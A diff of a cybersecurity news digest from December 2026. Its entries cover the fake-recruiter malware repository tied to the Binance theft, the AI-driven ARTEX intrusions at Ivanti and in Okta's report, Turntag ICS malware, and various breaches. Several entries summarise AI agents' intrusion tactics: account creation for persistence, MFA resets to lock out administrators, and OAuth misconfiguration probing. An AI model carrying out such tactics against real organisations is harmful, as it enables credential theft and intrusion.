+### [The job interview that led to Binance’s $6.3 billion crypto heist](https://www.bitdefender.com/en-us/blog/hotforsecurity/job-interview-binances-6-3-billion-crypto-heist)
+2026-12-23 · Graham Cluley
+Evidence: press · single source · full text
+
+> Unfortunately for the unsuspecting victims, the repository contained malware, which helped the hackers steal credentials and, ultimately, cryptocurrency
+
+If you applied for a job as a software engineer, you wouldn't be surprised to be set a coding test as part of the interview process. That would be normal. What isn't normal is to learn that you have helped hackers steal US $6.3 billion.
+
+And that's what happened to an engineer at the Binance cryptocurrency exchange, after he was approached by a fake blockchain startup called CITA Lab, operated by North Korean hackers.
+
+In an alert published late last week, the FBI said the TraderTraitor hacking group had been using the fictitious CITA Lab firm since at least late July to target DevOps staff at blockchain and cryptocurrency companies.
+
+CITA Lab went to some effort to look like a genuine company. In mid-October, roughly two weeks before the heist, it even published an article advising firms on how to prepare for a penetration test - although it appears to have accidentally left an AI prompt in the text.
+
+On LinkedIn, X, Facebook, and various recruitment websites, CITA Lab had advertised for vacancies. Recruiters representing CITA Lab also messaged potential recruits directly, asking them to complete tests which involved cloning a code repository and running it on their own computer.
+
+Unfortunately for the unsuspecting victims, the repository contained malware, which helped the hackers steal credentials and, ultimately, cryptocurrency.
+
+Although the FBI's alert does not mention Binance, Bloomberg has reported that Binance has confirmed CITA Lab targeted one of its software engineers.
+
+According to the repghosort, a Binance engineer was approached by a recruiter in September via the Chinese job site Maimai. Following the initial interview, the engineer was passed on to CITA Lab's supposed CEO, who tasked him with a coding challenge.
+
+It's important to note that the recruiters themselves may not have known who they were really working for. According to Bloomberg, CITA Lab hired real recruiters, paid them in cryptocurrency, and gave them a list of firms in the cryptocurrency sector to target.
+
+When Hot for Security first reported on the Binance breach, investigators were still examining whether an engineer's compromised laptop had opened the door to hackers.
+
+But now it transpires that more than one computer appears to have been breached. Binance says that one of its engineers downloaded the "assignment" to his work computer, where its malware went undetected.
+
+On October 20, the attackers used that computer and an internal AI tool to seize control of two more engineers' devices. On October 29, the theft occurred.
+
+Within days of the heist, scammers were exploiting the news of the huge hack of Binance. For instance, bogus compensation offers were spammed out hoping to fool cryptocurrency investors who had let their guard down.
+
+CITA Lab's website went offline in October, but - of course - there is little to stop similar tricks being used in the future under different guises.
+
+For this reason it is essential that users properly research recruitment firms before engaging with them. In particular, developers should not clone, download, or run code from an unverified repository on a work or personal computer. If you must examine code, do so in an isolated environment where the amount of harm which can be caused is significantly reduced.
+
+Finally, encourage staff to report any suspicious recruitment approaches they might receive. That might be tricky, because few workers will be keen to tell their bosses that they have been looking for work elsewhere.
+
 ### [Cyberattack in Belgium: 143 municipalities listed after the hacking of Total Waste Solutions](https://databreaches.net/2026/12/23/cyberattack-in-belgium-143-municipalities-listed-after-the-hacking-of-total-waste-solutions/)
 2026-12-23 · Databreaches.net
 Evidence: press · single source · excerpt only
@@ -423,6 +1263,10 @@ Deloitte data breach exposed info of nearly 390,000 employees
 
 1Password links November security breach to fake job interview
 
+### [Fidelity International data breach exposes customer details](https://news.google.com/rss/articles/CBMizAFBVV95cUxQby1LMGlUbmJHTWZNV0lLcy1aVXhFQVpIdWFueTFEdE1uSjV1OTlhaUs1b1huVjhKU3R1bVZ4Ym5LdERIQ09IU3l6a3VMTXFhMHlsdm1rTWg3NTVFdWQxdWFuSXNBWXpOaGlxbkpOOHhEcnE3X2RRTGlLZThfcUNnZl9kZmtVU2dTWFVQZUt3M295STAzRjNlamhLbGZmWk1PNDFYdmM1ZEN4c3dDWXNHd01zajhFV1BlQmx1cG1UV1lUZ3RqazJlRUpORDI?oc=5)
+2026-12-23 · Google News: NCC Group · NCC Group
+Evidence: aggregator · aggregator only · no text
+
 ### [Scylla Attacker Got Back In Using Stolen Credentials ScyllaDB Had Already Deleted From Jenkins](https://thehackernews.com/2026/12/scylla-attacker-got-back-in-using.html)
 2026-12-23 · The Hacker News
 Evidence: press · single source · full text
@@ -735,7 +1579,7 @@ Bri Frost, director of product management at Cloud Range, urged security teams t
 
 ### [Alleged ShinyHunters members accused of hacking over 60 companies, founding BreachForums](https://www.helpnetsecurity.com/2026/12/23/shinyhunters-breachforums-suspects-charged/)
 2026-12-23 · Help Net Security
-Evidence: press · 4 sources · full text
+Evidence: press · 3 sources · full text
 
 > Two Frenchmen accused of hacking companies under the ShinyHunters name and founding BreachForums have been charged in the US
 
@@ -2366,7 +3210,7 @@ Microsoft: Windows IIS2Bleed flaw now exploited in attacks
 Microsoft: Users may need to reinstall Windows to fix update failures
 
 ### [Introducing Autonomous WAF: The attack is in the pattern](https://blog.cloudflare.com/autonomous-waf/)
-2026-12-22 · Cloudflare Security · Cloudflare
+2026-12-22 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > Today, we are announcing Autonomous WAF, a new capability of Cloudflare WAF that analyzes a zone's traffic over time to identify anomalies, stateful attacks, and agentic...
@@ -2636,7 +3480,7 @@ Infrastructure linked to the operation ("sip.refund[.]ac") has been found to sta
 "The infrastructure links the phishing kit to a Telegram Mini App softphone with caller ID support and to the Jugged family of Telegram-sold IVR, calling, and SMS tools, including a two-way SMS tool loaded with alert templates for 12 US financial institutions. Together, these tools provide each stage of a phone-based banking scam."
 
 ### [Lessons from the front lines: Defending against AI-powered cyber attacks](https://blog.cloudflare.com/defending-against-ai-powered-cyber-attacks/)
-2026-12-22 · Cloudflare Security · Cloudflare
+2026-12-22 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > Another critical aspect to securing infrastructure from AI threats is ensuring all production and non-production domains are protected from web application, denial-of-service...
@@ -3024,14 +3868,6 @@ Trend Micro discloses data breach after NemesIIS attacks
 Ryanair data breach at payment provider impacts 500,000 passengers
 
 ShinyHunters FBI breach exposed sensitive data of at least 100,000 people
-
-### [UK: HMRC Data Breach Exposes 8.5 Million Taxpayers as Cover-Up Allegations Spark Outrage](https://databreaches.net/2026/12/22/uk-hmrc-data-breach-exposes-8-5-million-taxpayers-as-cover-up-allegations-spark-outrage/)
-2026-12-22 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> Ayesha Irum MS reports: Britain’s tax authority, HM Revenue and Customs (HMRC), is facing scrutiny after a 2023 cyberattack exposed personal information linked to 8
-
-Ayesha Irum MS reports: Britain’s tax authority, HM Revenue and Customs (HMRC), is facing scrutiny after a 2023 cyberattack exposed personal information linked to 8.5 million taxpayers through an unpatched server vulnerability. The UK’s Information Commissioner’s Office (ICO) reprimanded the agency over its security failures, while questions have emerged about why affected individuals were never...
 
 ### [CyberheistNews Vol 16 #50 Cyber Attacks Are Suddenly Everywhere And CEOs Freak Out](https://blog.knowbe4.com/cyberheistnews-vol-16-50-cyber-attacks-are-suddenly-everywhere-and-ceos-freak-out)
 2026-12-22 · KnowBe4 Blog
@@ -3893,38 +4729,6 @@ Previous analysis of the samples the two groups shared on their leak sites showe
 
 Nestle refrained from naming the threat actor responsible for the attack and did not comment on the ransom demand.
 
-### [Cyberattack Disrupts Healthcare Platform Used by 65,000 US Practitioners](https://www.securityweek.com/cyberattack-disrupts-healthcare-platform-used-by-65000-us-practitioners/)
-2026-12-22 · SecurityWeek
-Evidence: press · single source · full text
-
-> Some functions, including electronic prescribing and third-party integrations, will remain unavailable during the first stage of recovery
-
-A cyberattack targeting healthcare software provider AdvancedMD has been disrupting medical practices across the United States.
-
-The Utah-based company’s cloud platform serves more than 65,000 healthcare practitioners across more than 14,000 medical practices, as well as more than 900 medical billing firms.
-
-AdvancedMD shut down its entire platform on December 17 after discovering unauthorized activity on its systems. The shutdown disrupted access to medical records, appointment scheduling, electronic prescribing, telehealth, and billing services.
-
-“The service interruption was the result of this proactive security measure, not the intrusion itself,” AdvancedMD explained in a security incident notice.
-
-The company’s platform is expected to remain offline on Tuesday. Some functions, including electronic prescribing and third-party integrations, will remain unavailable during the first stage of recovery. All users will be required to change their passwords before regaining access.
-
-AdvancedMD currently does not believe the incident involved customer or patient personal or protected health information.
-
-Advertisement. Scroll to continue reading.
-
-The company has not disclosed the nature of the attack, and no known cybercrime group appears to have claimed responsibility.
-
-Affected customers include mental healthcare giant LifeStance Health, which disclosed a third-party data breach earlier this month. There does not seem to be any connection between the incidents.
-
-Alaska-based Northern Neurology is also impacted. It has asked patients to bring copies of medical records, imaging reports and laboratory results to appointments.
-
-Ohio-based mental healthcare provider The Affinity Center said its staff cannot access patient charts, appointment schedules or portal messages, and is experiencing prescription processing issues.
-
-Meanwhile, a proposed class action was filed against AdvancedMD in federal court in Utah on Monday on behalf of affected healthcare providers.
-
-The lawsuit alleges that despite advertising tested disaster recovery capabilities, AdvancedMD failed to provide alternative ways to access essential information during the shutdown, resulting in financial losses.
-
 ### [Archetyp dark web marketplace admin gets nine years in prison](https://www.bleepingcomputer.com/news/security/archetyp-dark-web-marketplace-admin-gets-nine-years-in-prison/)
 2026-12-22 · Bleeping Computer
 Evidence: press · 2 sources · full text
@@ -4018,14 +4822,6 @@ The researchers also found later versions of the payload attempted to retrieve t
 nodejs.org subsequently confirmed to SafeDep that its preview environment contained only information intended to be public, and that no secrets were exposed. The contents of the encrypted uploads from the other preview environments could not be independently verified by SafeDep.
 
 SafeDep researchers warned maintainers against running fork-controlled code in privileged GitHub Actions workflows. Other recommendations included restricting secrets available to preview deployments, and requiring approval before building contributions from external forks. Potentially exposed credentials were asked to be rotated, along with an investigation of the artifacts and build logs generated during the campaign.
-
-### [Ivanti down and out: Pulls IT service management cloud offline after AI-powered attack](https://www.theregister.com/security/2026/12/22/ivanti-down-and-out-pulls-it-service-management-cloud-offline-after-ai-powered-attack/5318108)
-2026-12-22 · The Register Security
-Evidence: press · single source · full text
-
-> "At this time, we do not believe that there is a Zero-day vulnerability being used in these attacks
-
-Corporate IT helpdesks and hubs are feeling the pain after Ivanti pulled its entire cloud-hosted IT Service Management (ITSM) platform offline in the wake of an AI-powered attack that handed hackers the credentials to customers' IT environments. The enterprise software slinger said in a security advisory that it first spotted suspicious activity in one of its cloud environments on December 17. By December 20, it was observing suspicious logins across additional environments, initially originating from Hong Kong, mainland China, and Singapore, prompting it to suspend all ITSM cloud services. "This has been an automated attack originating from AI tooling, including at least ARTEX, that has abused legitimate functionality," Ivanti said. "At this time, we do not believe that there is a Zero-day vulnerability being used in these attacks." Ivanti said the attackers accessed a database containing credentials customers had entrusted to its ITSM platform and that it has since received reports that those credentials were used for nefarious purposes in a limited number of customers' environments. The vendor said it is aware of a "handful" of customers whose data may have been compromised and had contacted those affected, though it stopped short of providing a precise figure. Microsoft said it has been tracking a campaign targeting Ivanti-related service principals and application integrations in customers' Entra ID tenants since December 19. The Windows maker has assigned the attackers the moniker Storm-3429. The miscreants have used compromised application credentials to access Microsoft Graph, conduct reconnaissance, search mailboxes, and establish persistent access to customers' environments. "We assess that the threat actor used an agentic offensive framework (AOF) to automate the activity," Microsoft's threat intelligence team said. "This highlights how attackers can combine compromised application credentials with AI-enabled tooling to accelerate reconnaissance and access to organizational resources without requiring interactive user sign-ins." Depending on the permissions customers granted their Ivanti integrations, the stolen credentials could give attackers access to connected mailboxes as well as directory and device data held in Microsoft's Entra ID and Intune. Ivanti wants customers to change any credentials and secrets that may have been exposed without waiting for ITSM to come back online. The vendor recommends starting with those used to access email and collaboration tools and identity management systems. Microsoft says customers should also check for rogue credentials added to applications and look for unusual service principal sign-ins. For customers wondering when they'll be able to get back to dealing with their IT tickets, Ivanti has little in the way of good news. The vendor has yet to provide an estimated time for service restoration and says the nature of the ARTEX attack ruled out switching customers over to its disaster recovery infrastructure. Customers hoping to get their hands on a backup or an export of outstanding support tickets to keep their service desks ticking over in the meantime are similarly out of luck. "All Ivanti resources are prioritizing containment and recovery actions," the vendor said. While Ivanti says its ITSM cloud infrastructure and codebase are separate from those underpinning its other products, its efforts to contain the attack are causing disruption elsewhere in its portfolio. Geographic IP restrictions imposed by the vendor mean Ivanti Neurons agents in Singapore, Beijing, Hong Kong, and Shanghai may also find themselves locked out. Ivanti has also advised customers running on-premises versions of its ITSM software to disable anonymous user functionality as a precaution. As of Tuesday morning, Ivanti's cloud status page continues to list the incident as unresolved. ®
 
 ### [Ivanti shuts down ITSM cloud services after AI-driven cyberattack](https://www.bleepingcomputer.com/news/security/ivanti-suspends-itsm-cloud-environments-after-ai-powered-cyberattack/)
 2026-12-22 · Bleeping Computer
@@ -5505,14 +6301,6 @@ We’ll keep sharing what we learn about ARTEX and the broader agentic threat la
 
 The post Meeting the pace of AI-powered attacks: New agentic defenses against ARTEX appeared first on Microsoft Security Blog.
 
-### [Two more alleged ShinyHunters named while accusations fly of murder-for-hire plot against ex-Google threat hunter](https://www.theregister.com/security/2026/12/22/two-more-alleged-shinyhunters-named-while-accusations-fly-of-murder-for-hire-plot-against-ex-google-threat-hunter/5318089)
-2026-12-22 · The Register Security
-Evidence: press · single source · full text
-
-> Van der Stap allegedly hired a thug named “Alex” to kill Austin Larsen, a prominent security researcher who tracked ShinyHunters and associated threat group The Com for Google’s...
-
-A US grand jury indictment unsealed on Monday names two alleged ShinyHunters members, 23-year-old Adel Zohair El Mainy and 27-year-old Rafael Lenoir. The two men, both French nationals, were arrested in France in 2025 and face prosecution. Also on Monday, another suspected ShinyHunter – one of the cybercrime gang’s alleged leaders, Pepijn van der Stap – appeared in a Dutch court where prosecutors reportedly named two intended victims of an alleged murder-for-hire plot that Van der Stap is accused of masterminding. Van der Stap allegedly hired a thug named “Alex” to kill Austin Larsen, a prominent security researcher who tracked ShinyHunters and associated threat group The Com for Google’s threat intelligence team. Wired first reported that Larsen was one of the two targeted individuals. The other alleged target was identified by Dutch news outlet RTL as “Adel E,” a French former member of ShinyHunters, who appears to be El Mainy. Larsen, who was first made aware of the murder plot against him in September, told The Register: “I am proud of my work tracking and disrupting cybercriminal groups and helping impacted organizations respond to their intrusions. Even after facing repeated threats and harassment from these groups over the years, the allegations in this case represent a serious escalation, and I am grateful to the FBI and Dutch authorities for their work.” Van der Stap, according to RTL, said the murder orders were “not meant to be taken seriously.” A ShinyHunters spokesperson previously told The Register, “we don't attack human beings.” According to the indictment, El Mainy and Lenoir were key members of ShinyHunters between 2020 and 2021, during which time they and other criminals victimized more than 60 companies in the US and abroad, stealing data and demanding ransom payments. In June 2023, the two men allegedly established BreachForums v2 as ShinyHunters’ primary data leak site and an online marketplace where other crooks could buy and sell stolen access credentials and hacking services. “El Mainy also profited by selling stolen data himself to forum members who reached out to him through the forum,” the court documents allege. “For example, in or about January 2024, El Mainy sold a database containing data that he had hacked from a telecommunications company that contained more than 70 million customer records, including the customers’ Social Security Numbers, dates of birth, and other PII to a member of BreachForums v2 for $10,000.” While the court documents don't name the victimized telecom firm, the date and 70 million customer record count match up with the massive AT&T breach, which has been attributed to ShinyHunters. By 2023, El Mainy had allegedly begun using the name ShinyHunters for his own cybercrime activities and extorting victim companies by demanding ransom payments in exchange for promising to destroy stolen data. In some cases, those promises were false, according to the court documents. “Not only did El Mainy lie to companies to obtain ransom payments, he also stole from other hackers by lying about the amount of ransom payments and keeping more than his agreed-upon share,” Acting US Attorney Neil Floyd for the Western District of Washington said in a statement, echoing allegations in the indictment. In one case, the crook allegedly demanded $300,000 to delete a foreign restaurant chain’s data. The victim paid him about $200,000, the court documents claim, adding that El Mainy did not delete the files. El Mainy apparently told his co-conspirators that he only received about $100,000 from the victim. After promising the other crims he would pay them 65 percent of the extortion money, he allegedly kept $135,000 of the payment instead of $70,000. El Mainy has been in French custody since his arrest in June 2025. Lenoir has been in French custody since his arrest in September 2025. If convicted in the US, the two men face lengthy sentences. The conspiracy charges carry a maximum penalty of 10 years in prison, and the conspiracy to commit wire fraud charge carries a maximum penalty of 27 years. Aggravated identity theft carries a mandatory penalty of two years in prison to run consecutively to any other sentence imposed, and wire fraud carries a maximum penalty of 20 years. In addition to El Mainy and Lenoir, at least three other alleged ShinyHunters members, including Van der Stap, have been arrested, and the FBI previously said law enforcement has arrested “multiple” suspects following the high-profile FBI hack in September. ®
-
 ### [How Zero Trust, MFA, Conditional Access and ITDR Stop Identity Attacks](https://www.sophos.com/en-us/blog/how-zero-trust-mfa-conditional-access-and-itdr-stop-identity-attacks)
 2026-12-22 · Sophos Blogs · Sophos
 Evidence: first-party · single source · full text
@@ -6725,76 +7513,6 @@ The check that matters most runs on the machine where the agent is about to exec
 
 If you have questions about your exposure, contact your Snyk account team or Snyk Support.
 
-### [Yazio data breach exposes personal data of 26.5 million users](https://www.bleepingcomputer.com/news/security/yazio-data-breach-exposes-personal-data-of-265-million-users/)
-2026-12-21 · Bleeping Computer
-Evidence: press · 5 sources · full text
-
-> The platform first disclosed the incident on December 2, explaining that the compromise occurred on November 15 and was discovered three days later
-
-Calorie-tracking app Yazio has suffered a data breach in an internal data analytics environment, exposing the personal information of more than 26 million users.
-
-The platform first disclosed the incident on December 2, explaining that the compromise occurred on November 15 and was discovered three days later.
-
-Yazio GmbH is a German health and fitness software company that creates the same-name nutrition tracker app available in over 150 countries, with over 50 million downloads on Google Play alone.
-
-Late last week, more details emerged about the incident as Yazio submitted notification samples to affected users in California and Texas.
-
-According to the letters, potentially compromised information for at least 26.5 million users may include the following data types:
-
-Full names
-
-Email addresses
-
-Dates of birth
-
-Weight, height, and dietary goals
-
-Subscription and invoice information
-
-City and postal code
-
-Data associated with connected services such as Polar
-
-Yazio says passwords, full credit card numbers, and bank account numbers were not compromised, and no user data was modified or deleted.
-
-The company says it has blocked unauthorized access, replaced compromised credentials and keys, revoked Polar integration tokens, and notified the relevant data protection authorities.
-
-It has also implemented additional security measures, improved system monitoring, and contracted external cybersecurity experts to help with remediation.
-
-While Yazio says it has found no evidence that the exposed data was published online or misused, it warned potentially impacted users to remain vigilant against unsolicited communications.
-
-The exposed information could be used in convincing phishing and fraud attempts, with malicious messages referencing genuine transaction or invoicing details.
-
-Users who receive suspicious communications are requested to forward them to help@yazio.com.
-
-Yazio said it would notify all affected users via email in the coming days. However, users who use the app without an account or have deleted their account may be unreachable.
-
-Right now, there is no recommendation to reset passwords; however, those using Polar integrations should reconnect them to re-synchronize.
-
-The company did not specify exactly how it was breached or identify the threat actors.
-
-BleepingComputer has contacted Yazio for more details about the incident, and we will update this post once we hear back.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Hackers steal data of 1.6 million SBC Medical Group customers
-
-Konami breach impacts up to 2.24 million accounts dating back to 2003
-
-Quest Diagnostics breach exposes health data of 2.45 million patients
-
-Luxury watchmaker OMEGA discloses data breach impacting customers
-
-Hostelworld data breach exposes guest bookings, contact details
-
 ### [Breaking the Agentic Attack Lifecycle: Tactical Defense Against Agentic Offensive Frameworks](https://unit42.paloaltonetworks.com/defense-against-agentic-offensive-frameworks/)
 2026-12-21 · Palo Alto Unit 42 · Palo Alto Networks
 Evidence: first-party · single source · full text
@@ -7182,80 +7900,6 @@ See how Tenable One Adversary View uses frontier reasoning to break attack paths
 ### [Pig Butchering Scam Adds Mobile Malware to Steal Crypto, Keychains](https://www.darkreading.com/mobile-security/pig-butchering-scam-mobile-malware-crypto-keychains)
 2026-12-21 · Dark Reading
 Evidence: press · single source · no text
-
-### [AI-powered ARTEX attacks target US chipmakers, federal agencies](https://www.bleepingcomputer.com/news/security/ai-powered-artex-attacks-target-us-chipmakers-federal-agencies/)
-2026-12-21 · Bleeping Computer
-Evidence: press · single source · full text
-
-> In many of these attacks, initial access was achieved through exposed valid account credentials or API/session tokens, likely stolen via malware or in supply-chain attacks
-
-An operation believed to serve China’s interests is using the ARTEX offensive framework to target U.S. semiconductor makers, federal organizations, and media entities.
-
-Okta Threat Intelligence tracks this activity cluster as O-UNC-103 and has identified overlaps in infrastructure and tactics, techniques, and procedures (TTPs) previously observed in operations by the Chinese threat group Vapor Panda. However, the company does not have high confidence in the attribution.
-
-According to Okta, the operations associated with O-UNC-103 target a broad range of organizations and industries, including:
-
-Semiconductor designers, foundries, and hardware suppliers
-
-Semiconductor and data center software providers
-
-Rare earth mineral suppliers
-
-AI and quantum computing investment firms
-
-U.S. federal regulators
-
-Think tanks and political organizations
-
-Telecommunications providers
-
-Research institutions
-
-U.S. and UK media organizations
-
-According to the identity and access management (IAM) company, the attacks began in early November, targeting the semiconductor industry, then shifted to media and publishing entities, with the latest activity on December 11.
-
-In many of these attacks, initial access was achieved through exposed valid account credentials or API/session tokens, likely stolen via malware or in supply-chain attacks.
-
-“During our analysis of these attacks, we observed compromises caused by common identity misconfigurations, such as unintended MFA bypass conditions or broken access control in a targeted web application,” Okta says.
-
-“However, the most common feature in all compromise events was a threat actor in possession of compromised credentials for highly privileged accounts.”
-
-Okta noted that in every successful intrusion where a password was provided, MFA wasn’t required by policy, which is a key security gap enabling compromise in those cases.
-
-After establishing access, AI agents created new accounts for persistence and reset passwords and multi-factor authentication (MFA) factors on privileged accounts to lock out legitimate administrators.
-
-The researchers also observed attempts to harvest additional OAuth client secrets.
-
-In most cases, the agents probed web applications for common OAuth 2.0 misconfigurations, including open redirects, insecure grant types, and improper JWT signature validation by APIs.
-
-Okta confirmed the attackers accessed Microsoft 365, cloud management consoles, developer tools, CI/CD systems, databases, and VPNs (focusing on clients commonly used in China).
-
-The report highlights clear signs of AI use in the attacks, such as sessions initiated on one operating system and completed on another within seconds.
-
-The complete list of indicators of compromise (IoCs) associated with this campaign is available here.
-
-Okta did not name any victimized or targeted entities or confirm whether any data was stolen in the attacks.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Italy and Switzerland warn of autonomous AI-driven cyberattacks
-
-FBI urges automated defenses against AI-powered cyberattacks
-
-UK probes suspected AI-powered cyberattack on pensions department
-
-CISA warns of hackers using AI tools to target federal agencies
-
-Barracuda links cloud breach to ARTEX AI-powered cyberattack
 
 ### [Ivanti Takes Cloud ITSM Offline After Attackers Use Stolen Credentials to Access Microsoft 365](https://thehackernews.com/2026/12/ivanti-takes-cloud-itsm-offline-after.html)
 2026-12-22 · The Hacker News
@@ -9609,21 +10253,9 @@ The supply chain is only one part of the story. The full report also covers:
 
 Methodology: Check Point Software commissioned independent research agency Censuswide to survey 204 Chief Information Security Officers and Heads of Security in large and medium-sized businesses across the UK in October 2026.
 
-### [N0n Ransomware targets Amazon, Accenture, Ford and Shopify, Raising concerns over large scale Data Theft](https://news.google.com/rss/articles/CBMi2AFBVV95cUxQU3l6Y1o2aGhMb2cwTUFYVmdXNDd1UVVXU0haUUpSQmd3bUxTbmRsTjNxaUUySVJaZGFEeXhJdllLc0lqbVZfaDZ1UVo4Qm16NU9wZk1QbUZfblgtbkM2ZHk2bGtNajY1bUhSNG4zLTdoMzhfdWVfRGpjb3hoSnh5ZjlnLU50ekpvVUlDUEY4NE1hWnpXLTFSai1nMUFyTlpVUWxNMG9HVjd6UzlHMVZrbEhtQ2hBaUpydU9UekpDVnNDT0Jkd2g5UWc3UUt2UVNhcXRhcmJuc28?oc=5)
-2026-12-21 · Google News: NCC Group · Accenture
-Evidence: aggregator · aggregator only · no text
-
-### [As financial sector maps out 2027 risks, AI hacking dominates concerns](https://news.google.com/rss/articles/CBMixwFBVV95cUxQam1zNHFTUXF5dW5jcWwwRnlxYlBYY1BicmlEX0sxR0s0VTB1WGhHX2J4YUpPZ3A2a3RUTHN6SUpfOXZndUlWNE42MHIxalR1QnUza01FU0VKWkw5QjBmZFlsZFF2OS1NRm1LVGpacVlYdGZBdDlTQnY3OVhiX2hnQ3lHVHZCLUtBOThERnVhZFJHa1B6dmtEQzBuYnFscHdFODZEcDhDZUcyd2J3aGszemkteHlQU2tYdTN5ZFZiN01vWUNFajVj0gHHAUFVX3lxTFBqbXM0cVNRcXl1bmNxbDBGeXFiUFhjUGJyaURfSzFHSzRVMHVYaEdfYnhhSk9ncDZrdFRMc3pJSl85dmd1SVY0TjYwcjFqVHVCdTNrTUVTRUpaTDlCMGZkWWxkUXY5LU1GbUtUalpxWVh0ZkF0OVNCdjc5WGJfaGdDeUdUdkItS0E5OERGdWFkUkdrUHp2a0RDMG5icWxwd0U4NkRwOENlRzJ3YndoazN6aS14eVBTa1h1M3lkVmI3TW9ZQ0VqNWM?oc=5)
+### [As financial sector maps out 2027 risks, AI hacking dominates concerns](https://news.google.com/rss/articles/CBMixwFBVV95cUxQTU81LU45UEl2S0VCU3R2TkxRLXNuM1laTVhZbXZOVzBMQ2pxVW80dlRXMTd2R1hmTjU0M1d5UUJFdWtOckthNE55dzZmaElqTFdVM0tMaVpfNzBubGRyX2Q3cG9temFaZXVLdk9uSTNLYkIzYlM2OE9QZHFkcklnY3Y3RDY0bUJ3SERoX0ZieHlYdmJ3NGFSem5IUEg4MlBjcV9TUzJQWmc4bDZ2NmdtNFl0TWdIeW91STA3U2JrMUlXaE5FcEhz0gHHAUFVX3lxTFBqbXM0cVNRcXl1bmNxbDBGeXFiUFhjUGJyaURfSzFHSzRVMHVYaEdfYnhhSk9ncDZrdFRMc3pJSl85dmd1SVY0TjYwcjFqVHVCdTNrTUVTRUpaTDlCMGZkWWxkUXY5LU1GbUtUalpxWVh0ZkF0OVNCdjc5WGJfaGdDeUdUdkItS0E5OERGdWFkUkdrUHp2a0RDMG5icWxwd0U4NkRwOENlRzJ3YndoazN6aS14eVBTa1h1M3lkVmI3TW9ZQ0VqNWM?oc=5)
 2026-12-20 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
-
-### [Never-before-seen cyberweapon used in US water system attacks](https://www.theregister.com/security/2026/12/19/never-before-seen-cyberweapon-used-in-us-water-system-attacks/5317848)
-2026-12-19 · The Register Security
-Evidence: press · 2 sources · full text
-
-> The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used in Iran-linked attacks...
-
-The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used in Iran-linked attacks on US water systems. Operational technology (OT) security firm Dragos spotted the tenth known strain of industrial control system (ICS) malware and named it Turntag. “Turntag can be used against all controllers, anywhere, indiscriminately, as long as they don't have security controls enabled, and it can be reached from the internet, which the ones that they targeted were,” Dragos’ adversary hunter Jay Deen told The Register. Deen focuses on Middle Eastern threat groups targeting OT infrastructure worldwide and describes Turntag as a relatively “low-sophistication” piece of malware: just two Python scripts totaling 400 lines of code. “It could be written by hand, but they probably did use an LLM to help them build it,” he told us. But low sophistication doesn’t make it ineffective. The malware doesn’t require any vulnerability to exploit, nor does it need controller management credentials. It searches for industrial controllers reachable from the internet and abuses the same native industrial protocol functions that legitimate operators use. In July 2026, a new threat group that Dragos calls Struvite targeted more than 2,000 internet-exposed Rockwell Automation programmable logic controllers (PLCs) across multiple countries, including the US, in a campaign that involved its Turntag malware. “What we saw behind the scenes: up to 100 [water utilities] were impacted,” Deen said. “And then we started seeing reports coming not just in the US water utilities, but beyond that. So we were liaising with the UK government and some of the power infrastructure that [has been] hit.” ICS malware: Stuxnet to Turntag Malware expressly designed to target industrial control systems and operational technology is a rare breed – there have only been 10 of these malicious tools ever discovered, compared to well over 1 billion unique IT malware samples with hundreds of thousands of new variants discovered every single day. However, unlike their IT counterparts, which do things like encrypt data and steal login credentials, OT and ICS malware are cyberweapons that connect the digital and physical worlds. They can cause real-world physical damage and threaten essential services, or even human safety. Researchers largely consider Stuxnet, discovered in 2010, to be the first industrial cyberweapon. It was reportedly developed in a joint operation between the US and Israel to sabotage Iran's uranium-enrichment centrifuges. In 2024, researchers discovered two new ICS-specific malware variants dubbed Fuxnet and FrostyGoop. Both were used in the Russia-Ukraine war, shutting off heat to more than 600 apartment buildings in Ukraine in one instance, and jamming communications to gas, water, and sewage network sensors in Moscow in the other. Historically, ICS malware has been time consuming and difficult to build, requiring deep operational tech knowledge and even deeper pockets. “But at number 10 and even number nine with FrostyGoop, they took a lot less effort to operationalize and have an effect in a real life situation,” Deen said. “These malware are becoming more accessible, and they're lowering the barrier of sophistication to what adversaries can then enter into the ICS landscape.” Meet Struvite In a December report, Dragos identified the threat group behind the Turntag malware campaign as Struvite. According to the OT threat hunters, the group has been targeting internet-exposed PLCs since March. In April, the FBI, CISA, and other federal agencies warned that Iranian-affiliated groups had escalated their intrusions into critical US water and energy facilities, in some cases disrupting operations by targeting internet-exposed PLCs, including Rockwell Automation's Allen-Bradley devices. While Dragos does not attribute cyberattacks to specific individuals or nation-states, it does say that Struvite has “directly impacted the water, oil and natural gas, and electric sectors throughout 2026,” and the report notes that Struvite’s Turntag malware campaign targeting PLCs does coincide with intrusions at more than 100 water utilities across the US. Security researchers have blamed these water system attacks on Iran, and attributed the PLC compromises to CyberAv3ngers, a hacktivist crew linked to Iran's Islamic Revolutionary Guard Corps (IRGC). Dragos, however, says CyberAv3ngers overlaps with the group it tracks as Bauxite, while tracking Struvite separately based on their respective OT and ICS threat profiles. One week, two waves The July water attacks ran in two waves over one week, according to Dragos’ reporting. Between July 26 and 27, miscreants compromised internet-exposed Rockwell Automation MicroLogix 1100 and 1400 controllers, changing passwords and IP addresses, which caused operators to lose visibility and control over the devices. While Dragos wasn’t able to analyze the tooling used in this first wave, the OT threat hunters say it was likely based on EtherSploit/IP, a publicly available ICS security exploitation tool designed to interact with Rockwell Automation MicroLogix controllers. The attacks targeted water and wastewater systems in at least 12 states, according to public reporting cited by Dragos. Then, between July 28 and 31, a second wave of attacks by the same attackers, this time using Turntag, hit about 300 CompactLogix controllers. Around 97 percent of the targeted controllers had at least one value altered. “This activity did not attempt to lock operators out of the controllers. 